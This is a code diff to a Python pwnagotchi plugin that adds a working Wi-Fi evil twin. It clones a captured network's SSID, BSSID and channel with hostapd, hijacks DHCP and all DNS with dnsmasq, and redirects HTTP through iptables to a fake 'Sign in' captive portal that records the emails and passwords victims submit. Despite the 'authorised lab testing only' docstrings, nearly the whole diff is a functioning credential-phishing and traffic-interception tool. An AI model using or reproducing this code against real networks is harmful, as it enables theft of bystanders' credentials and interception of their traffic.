@@ -15,6 +15,7 @@ import collections
 import hashlib
 import hmac
 import http.client
+import http.server
 import json
 import logging
 import math
@@ -34,6 +35,7 @@ import sys
 import tempfile
 import threading
 import time
+import urllib.parse
 
 VERSION = "0.5.0"
 PROTOCOL = 1
@@ -70,9 +72,28 @@ PORTAL_HTML = (
     "padding:.7rem;border-radius:.6rem;border:1px solid #333;background:#161618;"
     "color:inherit;box-sizing:border-box}button{background:#3b5bdb;border:0}"
     "</style><main><h1>Wi-Fi</h1><p>Sign in to continue.</p>"
-    "<form><input name=u placeholder=Email autocomplete=off>"
+    "<form method=post action=/login><input name=u placeholder=Email autocomplete=off>"
     "<input name=p type=password placeholder=Password autocomplete=off>"
     "<button>Connect</button></form></main>\n")
+PORTAL_DONE = (
+    "<!doctype html><meta charset=utf-8>"
+    "<meta name=viewport content='width=device-width,initial-scale=1'>"
+    "<title>Connecting</title>"
+    "<style>body{font:16px system-ui;margin:0;display:grid;place-items:center;"
+    "min-height:100vh;background:#0b0b0c;color:#e6e6e6;text-align:center}"
+    "</style><main><h1>Connecting\u2026</h1><p>One moment.</p></main>\n")
+
+# The real evil twin: a managed-mode AP served by hostapd and dnsmasq, on a
+# virtual interface added to the monitor radio's phy. Addresses and names are
+# fixed here; nothing in them ever comes from the phone.
+TWIN_DIR = os.path.join(STATE_DIR, "twin")
+TWIN_IFACE = "gd-ap0"
+TWIN_CIDR = PORTAL_ADDR + "/24"
+TWIN_RANGE = ("10.0.0.10", "10.0.0.200")
+TWIN_NAT_CHAIN = "GOTCHIDOCK"
+TWIN_CAPTURE_MAX = 50
+TWIN_QUERY_MAX = 50
+TWIN_CLIENT_MAX = 64
 
 log = logging.getLogger("gotchidock")
 
@@ -856,6 +877,302 @@ class Bettercap:
         return data
 
 
+class System:
+    """The privileged host commands the evil twin needs, as fixed argv (no shell).
+
+    pwnagotchi runs as root, so these run directly. A fake stands in for it in tests."""
+
+    def run(self, argv, timeout=8):
+        return subprocess.run(list(argv), timeout=timeout, check=True, stdin=subprocess.DEVNULL,
+                              stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+
+    def try_run(self, argv, timeout=8):
+        try:
+            self.run(argv, timeout=timeout)
+            return True
+        except (OSError, subprocess.SubprocessError):
+            return False
+
+    def output(self, argv, timeout=6):
+        try:
+            return self.run(argv, timeout=timeout).stdout.decode("utf-8", "replace")
+        except (OSError, subprocess.SubprocessError):
+            return ""
+
+    def spawn(self, argv):
+        return subprocess.Popen(list(argv), stdin=subprocess.DEVNULL,
+                                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+    def which(self, name):
+        return shutil.which(name)
+
+    def tail_text(self, path, limit=256 * 1024):
+        try:
+            with open(path, "rb") as fp:
+                try:
+                    fp.seek(max(0, os.fstat(fp.fileno()).st_size - limit))
+                except OSError:
+                    pass
+                return fp.read(limit).decode("utf-8", "replace")
+        except OSError:
+            return ""
+
+
+class Portal:
+    """A tiny captive-portal server. It serves one fixed page and records what is typed.
+
+    Submissions are kept in memory only, so the operator of an authorised test can see
+    that a client reached the portal and what it would have handed over. Nothing is
+    written to disk and nothing leaves the Pi but the paired phone's own channel."""
+
+    def __init__(self):
+        self.captured = collections.deque(maxlen=TWIN_CAPTURE_MAX)
+        self.lock = threading.Lock()
+        self.httpd = None
+        self.thread = None
+
+    def record(self, ip, user, password):
+        if not user and not password:
+            return
+        with self.lock:
+            self.captured.append({"time": int(time.time()), "ip": clean(ip, 45),
+                                  "user": clean(user, 128), "pass": clean(password, 128)})
+
+    def snapshot(self):
+        with self.lock:
+            return [dict(c) for c in self.captured]
+
+    def _handler(self):
+        portal = self
+
+        class Handler(http.server.BaseHTTPRequestHandler):
+            protocol_version = "HTTP/1.1"
+
+            def log_message(self, *args):
+                pass
+
+            def _page(self, body):
+                raw = body.encode("utf-8")
+                self.send_response(200)
+                self.send_header("Content-Type", "text/html; charset=utf-8")
+                self.send_header("Content-Length", str(len(raw)))
+                self.send_header("Connection", "close")
+                self.end_headers()
+                self.wfile.write(raw)
+
+            def do_GET(self):
+                self._page(PORTAL_HTML)
+
+            def do_POST(self):
+                try:
+                    length = min(4096, max(0, int(self.headers.get("Content-Length") or 0)))
+                except ValueError:
+                    length = 0
+                raw = self.rfile.read(length) if length else b""
+                fields = urllib.parse.parse_qs(raw.decode("utf-8", "replace"))
+                ip = self.client_address[0] if self.client_address else ""
+                portal.record(ip, (fields.get("u") or [""])[0], (fields.get("p") or [""])[0])
+                self._page(PORTAL_DONE)
+
+        return Handler
+
+    def start(self, address=PORTAL_ADDR, port=80):
+        self.httpd = http.server.ThreadingHTTPServer((address, port), self._handler())
+        self.httpd.daemon_threads = True
+        self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
+        self.thread.start()
+
+    def stop(self):
+        httpd = self.httpd
+        self.httpd, self.thread = None, None
+        if httpd is not None:
+            try:
+                httpd.shutdown()
+                httpd.server_close()
+            except Exception:
+                pass
+
+
+class EvilTwin:
+    """A real evil twin on the monitor radio: a hostapd AP with dnsmasq DHCP/DNS and a
+    captive portal, for authorised lab testing only.
+
+    It adds a managed-mode virtual interface on the monitor interface's phy, so bettercap
+    keeps the radio for recon on the twin's locked channel. Every command and file is
+    fixed here; only the SSID, BSSID and channel of the chosen capture vary, and each is
+    validated first. The AP is open, since an open SSID with a captive portal is what a
+    client falls into; the portal records the password it is given."""
+
+    QUERY = re.compile(r"query\[[^\]]+\] (\S+) from ")
+    STATION = re.compile(r"Station ([0-9a-fA-F]{2}(?::[0-9a-fA-F]{2}){5})")
+
+    def __init__(self, monif, system=None, iface=TWIN_IFACE, portal=None, twin_dir=TWIN_DIR):
+        self.monif = monif
+        self.system = system or System()
+        self.iface = iface
+        self.portal = portal if portal is not None else Portal()
+        self.dir = twin_dir
+        self.LEASES = os.path.join(twin_dir, "leases")
+        self.DNS_LOG = os.path.join(twin_dir, "dns.log")
+        self.HOSTAPD_CONF = os.path.join(twin_dir, "hostapd.conf")
+        self.DNSMASQ_CONF = os.path.join(twin_dir, "dnsmasq.conf")
+        self.hostapd = self.dnsmasq = None
+        self.up = False
+
+    def available(self):
+        return bool(self.monif and all(self.system.which(b)
+                    for b in ("hostapd", "dnsmasq", "iw", "iptables", "ip")))
+
+    def alive(self):
+        return bool(self.up and self.hostapd is not None and self.hostapd.poll() is None)
+
+    def _hostapd_conf(self, ssid_bytes, bssid, channel):
+        lines = ["interface=%s" % self.iface, "driver=nl80211",
+                 "ssid2=%s" % ssid_bytes.hex(), "utf8_ssid=1", "bssid=%s" % bssid,
+                 "hw_mode=%s" % ("a" if channel >= 36 else "g"), "channel=%d" % channel,
+                 "ignore_broadcast_ssid=0"]
+        return "\n".join(lines) + "\n"
+
+    def _dnsmasq_conf(self):
+        lo, hi = TWIN_RANGE
+        lines = ["interface=%s" % self.iface, "bind-interfaces", "except-interface=lo",
+                 "dhcp-authoritative", "dhcp-range=%s,%s,255.255.255.0,2h" % (lo, hi),
+                 "dhcp-option=3,%s" % PORTAL_ADDR, "dhcp-option=6,%s" % PORTAL_ADDR,
+                 "address=/#/%s" % PORTAL_ADDR, "no-resolv", "no-hosts", "log-queries",
+                 "log-facility=%s" % self.DNS_LOG, "dhcp-leasefile=%s" % self.LEASES]
+        return "\n".join(lines) + "\n"
+
+    @staticmethod
+    def _write(path, text):
+        tmp = path + ".tmp"
+        with open(tmp, "w", encoding="utf-8") as fp:
+            fp.write(text)
+        os.replace(tmp, path)
+
+    def start(self, ssid_bytes, bssid, channel):
+        """Bring the twin up, or raise RogueError and leave nothing running."""
+        ssid_bytes = bytes(ssid_bytes)
+        if not (1 <= len(ssid_bytes) <= 32) or not re.fullmatch(r"[0-9a-f]{2}(:[0-9a-f]{2}){5}", bssid) \
+                or not (isinstance(channel, int) and not isinstance(channel, bool) and channel_freq(channel)):
+            raise RogueError("no_ap")
+        try:
+            os.makedirs(self.dir, mode=0o755, exist_ok=True)
+            for path in (self.LEASES, self.DNS_LOG):
+                open(path, "w").close()
+            self._write(self.HOSTAPD_CONF, self._hostapd_conf(ssid_bytes, bssid, channel))
+            self._write(self.DNSMASQ_CONF, self._dnsmasq_conf())
+        except OSError:
+            raise RogueError("failed")
+        s = self.system
+        try:
+            s.try_run(["iw", "dev", self.iface, "del"])
+            if not s.try_run(["iw", "dev", self.monif, "interface", "add", self.iface, "type", "__ap"]):
+                raise RogueError("failed")
+            s.try_run(["ip", "link", "set", self.iface, "address", bssid])
+            if not (s.try_run(["ip", "addr", "flush", "dev", self.iface])
+                    and s.try_run(["ip", "addr", "add", TWIN_CIDR, "dev", self.iface])
+                    and s.try_run(["ip", "link", "set", self.iface, "up"])):
+                raise RogueError("failed")
+            self.hostapd = s.spawn(["hostapd", self.HOSTAPD_CONF])
+            self.dnsmasq = s.spawn(["dnsmasq", "--keep-in-foreground", "--conf-file=" + self.DNSMASQ_CONF])
+            self._nat_up()
+            self.portal.start()
+            self.up = True
+            log.info("[gotchidock] evil twin up on %s", self.iface)
+        except RogueError:
+            self.stop()
+            raise
+        except (OSError, subprocess.SubprocessError):
+            self.stop()
+            raise RogueError("failed")
+
+    def _nat_up(self):
+        s = self.system
+        s.try_run(["iptables", "-t", "nat", "-N", TWIN_NAT_CHAIN])
+        s.try_run(["iptables", "-t", "nat", "-F", TWIN_NAT_CHAIN])
+        s.try_run(["iptables", "-t", "nat", "-A", TWIN_NAT_CHAIN, "-p", "tcp", "--dport", "80",
+                   "-j", "DNAT", "--to-destination", "%s:80" % PORTAL_ADDR])
+        if not s.try_run(["iptables", "-t", "nat", "-C", "PREROUTING", "-i", self.iface, "-j", TWIN_NAT_CHAIN]):
+            s.try_run(["iptables", "-t", "nat", "-A", "PREROUTING", "-i", self.iface, "-j", TWIN_NAT_CHAIN])
+
+    def _nat_down(self):
+        s = self.system
+        s.try_run(["iptables", "-t", "nat", "-D", "PREROUTING", "-i", self.iface, "-j", TWIN_NAT_CHAIN])
+        s.try_run(["iptables", "-t", "nat", "-F", TWIN_NAT_CHAIN])
+        s.try_run(["iptables", "-t", "nat", "-X", TWIN_NAT_CHAIN])
+
+    def stop(self):
+        """Tear everything down, best effort, whatever came up."""
+        self.portal.stop()
+        for proc in (self.dnsmasq, self.hostapd):
+            if proc is None:
+                continue
+            try:
+                proc.terminate()
+                proc.wait(timeout=4)
+            except (OSError, subprocess.SubprocessError):
+                try:
+                    proc.kill()
+                except OSError:
+                    pass
+        self.dnsmasq = self.hostapd = None
+        self._nat_down()
+        self.system.try_run(["ip", "addr", "flush", "dev", self.iface])
+        self.system.try_run(["ip", "link", "set", self.iface, "down"])
+        self.system.try_run(["iw", "dev", self.iface, "del"])
+        self.up = False
+
+    def _clients(self):
+        found, cur = [], None
+        for line in self.system.output(["iw", "dev", self.iface, "station", "dump"]).splitlines():
+            m = self.STATION.search(line.strip())
+            if m:
+                mac = m.group(1).replace(":", "").lower()
+                cur = {"id": hashlib.sha256(mac.encode()).hexdigest()[:16], "rssi": None}
+                found.append(cur)
+                if len(found) >= TWIN_CLIENT_MAX:
+                    break
+            elif cur is not None and line.strip().startswith("signal:"):
+                sm = re.search(r"(-?\d+)", line)
+                if sm:
+                    cur["rssi"] = max(-128, min(0, int(sm.group(1))))
+        return found
+
+    def _leases(self):
+        found = []
+        for line in self.system.tail_text(self.LEASES).splitlines():
+            parts = line.split()
+            if len(parts) < 3:
+                continue
+            mac = parts[1].replace(":", "").lower()
+            if not re.fullmatch(r"[0-9a-f]{12}", mac):
+                continue
+            name = parts[3] if len(parts) > 3 and parts[3] != "*" else ""
+            found.append({"id": hashlib.sha256(mac.encode()).hexdigest()[:16],
+                          "ip": clean(parts[2], 45), "name": clean(name, 63)})
+            if len(found) >= TWIN_CLIENT_MAX:
+                break
+        return found
+
+    def _queries(self):
+        names, seen = [], set()
+        for line in reversed(self.system.tail_text(self.DNS_LOG).splitlines()):
+            m = self.QUERY.search(line)
+            if not m:
+                continue
+            name = clean(m.group(1), 80)
+            if name and name not in seen:
+                seen.add(name)
+                names.append(name)
+                if len(names) >= TWIN_QUERY_MAX:
+                    break
+        return names
+
+    def diagnostics(self):
+        return {"clients": self._clients(), "leases": self._leases(),
+                "queries": self._queries(), "captured": self.portal.snapshot()}
+
+
 class RogueController:
     """Lab-only Wi-Fi actions, driven through bettercap's local API."""
 
@@ -870,11 +1187,12 @@ class RogueController:
     }
     ID = re.compile(r"[0-9a-f]{16}")
 
-    def __init__(self, captures, bettercap=None, clock=time.monotonic):
+    def __init__(self, captures, bettercap=None, clock=time.monotonic, twin=None):
         self.captures, self.bettercap, self.clock = captures, bettercap, clock
+        self.twin = twin
         self.lock = threading.Lock()
         self.active, self.item, self.encrypted = False, None, False
-        self.portal = False
+        self.portal, self.twin_on = False, False
         self.started_wifi, self.original_channels = False, None
         self.last_action = -1e9
         self.status_cache, self.status_at, self.status_key = None, -1e9, None
@@ -1033,7 +1351,7 @@ class RogueController:
 
     def _clear_locked(self):
         self.active, self.item, self.encrypted = False, None, False
-        self.portal = False
+        self.portal, self.twin_on = False, False
         self.started_wifi, self.original_channels = False, None
 
     def _status_locked(self, force=False, item=None):
@@ -1046,22 +1364,33 @@ class RogueController:
             cached = self.status_cache
             return {**cached, "channels": list(cached["channels"]),
                     "target": dict(cached["target"]) if cached["target"] is not None else None}
+        portal_avail = self.twin.available() if self.twin is not None else False
         wifi = self._wifi_locked(timeout=2)
         if wifi is None:
             result = {"active": self.active, "item": self.item if self.active else None,
                       "available": False, "encrypted": self.active and self.encrypted,
-                      "portal": False, "portal_available": False,
+                      "portal": False, "portal_available": portal_avail,
                       "channels": [], "target": None}
         else:
-            if self.active and not wifi["running"]:
+            if self.twin_on and self.twin is not None and not self.twin.alive():
+                self.twin.stop()
+                self._clear_locked()
+                target_item = item if isinstance(item, str) and self.ID.fullmatch(item) else None
+            elif self.active and not self.twin_on and not wifi["running"]:
                 self._clear_locked()
                 target_item = item if isinstance(item, str) and self.ID.fullmatch(item) else None
             target = self._target_locked(target_item) if target_item else None
+            if self.twin is None:
+                portal_avail = wifi["portal"]
+            live = self.twin.alive() if (self.twin_on and self.twin is not None) else wifi["portal_on"]
             result = {"active": self.active, "item": self.item if self.active else None,
                       "available": True, "encrypted": self.active and self.encrypted,
-                      "portal": self.active and self.portal and wifi["portal_on"],
-                      "portal_available": wifi["portal"],
+                      "portal": self.active and self.portal and live,
+                      "portal_available": portal_avail,
                       "channels": list(wifi["channels"]), "target": target}
+            if self.active and self.twin_on and self.twin is not None:
+                result["twin"] = True
+                result.update(self.twin.diagnostics())
         self.status_cache, self.status_at, self.status_key = result, now, key
         return {**result, "channels": list(result["channels"]),
                 "target": dict(result["target"]) if result["target"] is not None else None}
@@ -1099,7 +1428,10 @@ class RogueController:
 
     def _restore_locked(self, started_wifi, channels, timeout):
         """Best effort: stop the portal and AP, then put recon back as it was."""
-        if self.portal:
+        if self.twin_on and self.twin is not None:
+            self.twin.stop()
+            self.twin_on = False
+        elif self.portal:
             self._portal_down_locked()
         wifi = self._wifi_locked(timeout=3)
         if wifi is None:
@@ -1179,18 +1511,47 @@ class RogueController:
                 raise RogueError("unavailable")
             if self.active and wifi["running"]:
                 raise RogueError("busy")
-            if portal and not wifi["portal"]:
-                raise RogueError("no_portal")
+            if portal:
+                if self.twin is not None:
+                    if not self.twin.available():
+                        raise RogueError("no_portal")
+                elif not wifi["portal"]:
+                    raise RogueError("no_portal")
             self._clear_locked()
             data = self._read_capture(name)
             info = rogue_ap_info(name, data)
             if info is None:
                 raise RogueError("no_ap")
+            channels = list(wifi["channels"])
+            started_wifi = not wifi["running"]
+            # The real evil twin: hostapd serves the AP, so bettercap only keeps recon
+            # on the twin's channel; there is no cloned beacon and no encryption flag.
+            if portal and self.twin is not None:
+                try:
+                    if started_wifi:
+                        self._run_locked("wifi.recon on")
+                    self._run_locked("wifi.recon.channel %d" % info["channel"])
+                except BettercapError:
+                    self._restore_locked(started_wifi, channels, self.STOP_TIMEOUT)
+                    self._clear_locked()
+                    self.status_cache = None
+                    raise RogueError("failed")
+                try:
+                    self.twin.start(info["ssid"].encode("utf-8", "replace"), info["bssid"], info["channel"])
+                except RogueError:
+                    self._restore_locked(started_wifi, channels, self.STOP_TIMEOUT)
+                    self._clear_locked()
+                    self.status_cache = None
+                    raise
+                self.active, self.item, self.encrypted = True, item, False
+                self.portal, self.twin_on = True, True
+                self.started_wifi, self.original_channels = started_wifi, channels
+                self.status_cache = None
+                log.info("[gotchidock] evil twin started")
+                return self._status_locked(force=True, item=item)
             ssid = rogue_value(info["ssid"])
             if ssid is None:
                 raise RogueError("no_ap")
-            channels = list(wifi["channels"])
-            started_wifi = not wifi["running"]
             try:
                 if started_wifi:
                     self._run_locked("wifi.recon on")
@@ -1251,6 +1612,9 @@ class RogueController:
             return self._status_locked(force=True)
 
     def _stop_locked(self, raise_errors):
+        if self.twin_on and self.twin is not None:
+            self.twin.stop()
+            self.twin_on, self.portal = False, False
         wifi = self._wifi_locked(timeout=3)
         if wifi is None or not self._restore_locked(self.started_wifi, self.original_channels, self.STOP_TIMEOUT):
             if raise_errors:
@@ -2199,13 +2563,16 @@ if plugins:
                 port = int(bc.get("port", 8081))
             except (TypeError, ValueError):
                 port = 8081
+            monif = main.get("iface")
+            if not (isinstance(monif, str) and re.fullmatch(r"[A-Za-z0-9_.-]{1,15}", monif)):
+                monif = "wlan0mon"
             self.rogue = RogueController(self.captures, Bettercap(
                 host=bc.get("hostname") or "localhost",
                 scheme=bc.get("scheme") or "http",
                 port=port,
                 username=bc.get("username") or "pwnagotchi",
                 password=bc.get("password") or "pwnagotchi",
-            ))
+            ), twin=EvilTwin(monif))
             self.LOGS = {"pwnagotchi": config["main"]["log"]["path"],
                          "bettercap": next(filter(os.path.exists, BETTERCAP_LOGS), BETTERCAP_LOGS[0])}
             try:
